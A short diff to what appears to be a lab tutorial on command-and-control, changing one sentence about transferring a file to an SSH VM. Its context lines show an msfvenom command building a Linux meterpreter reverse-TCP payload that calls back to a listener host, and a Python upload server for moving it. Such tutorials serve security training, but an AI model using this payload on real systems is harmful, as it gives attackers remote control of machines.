@@ -51,8 +51,9 @@ msfvenom -p linux/x64/meterpreter/reverse_tcp LHOST=192.168.77.60 LPORT=C2_PORT 
 ```
 - I will be using 12443
 
-**Now you can start up your python server and transfer it to your VM**
+**Now you can start up your python server and transfer it to your SSH VM**
 
 ```
 python3 -m uploadserver 8000
 ```
+
